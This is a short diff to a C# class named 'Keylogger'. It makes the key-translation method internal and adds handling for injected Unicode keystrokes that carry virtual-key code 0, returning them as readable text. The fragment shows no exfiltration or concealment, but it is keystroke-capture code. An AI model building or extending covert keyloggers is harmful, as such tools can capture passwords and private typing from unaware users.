@@ -530,8 +530,15 @@ public sealed class Keylogger : IDisposable
         return processName;
     }
 
-    private string? TranslateKey(uint vk, uint scan)
+    internal string? TranslateKey(uint vk, uint scan)
     {
+        // Literal Unicode injection uses VK 0 and carries the character in the scan field.
+        if (vk == 0)
+        {
+            var literal = (char)(scan & 0xFFFF);
+            return literal >= 0x20 && !char.IsControl(literal) ? literal.ToString() : null;
+        }
+
         switch (vk)
         {
             case 0x08: return "[BACKSPACE]";
